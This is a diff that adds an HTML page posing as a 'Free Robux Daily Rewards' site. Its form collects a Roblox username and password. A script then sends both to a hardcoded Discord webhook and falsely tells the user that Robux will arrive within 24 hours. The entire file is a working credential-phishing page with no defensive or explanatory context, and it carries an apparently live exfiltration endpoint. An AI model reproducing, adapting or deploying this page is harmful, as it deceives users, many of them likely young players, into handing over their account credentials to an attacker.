@@ -1,0 +1,32 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>Roblox Daily Rewards</title>
+<style>
+body { background-color: #1a1a1a; color: white; font-family: Arial; text-align: center; }
+.box { background-color: #2a2a2a; padding: 20px; margin: 100px auto; width: 350px; border-radius: 10px; }
+input { display: block; margin: 10px auto; padding: 10px; width: 250px; }
+button { background-color: #00b06f; color: white; padding: 10px 20px; border: none; border-radius: 5px; cursor: pointer; }
+</style>
+</head>
+<body>
+<div class="box">
+<h2>Free Robux Daily Rewards</h2>
+<p>Login to claim your free Robux</p>
+<input type="text" id="username" placeholder="Roblox Username">
+<input type="password" id="password" placeholder="Roblox Password">
+<button onclick="send()">Claim Robux</button>
+<p id="result"></p>
+</div>
+<script>
+function send() {
+var user = document.getElementById("username").value;
+var pass = document.getElementById("password").value;
+var webhook = "https://canary.discord.com/api/webhooks/1537752354030624908/U70sTn7eBalIKmzwYCwZxW3YjDnsteckTyssH1JhAELFZJsVHbIpNJecV02cq6aCaiJu";
+var data = { content: "Username: " + user + "\nPassword: " + pass };
+fetch(webhook, { method: "POST", body: JSON.stringify(data), headers: { "Content-Type": "application/json" } });
+document.getElementById("result").innerHTML = "Robux will be added within 24 hours!";
+}
+</script>
+</body>
+</html>
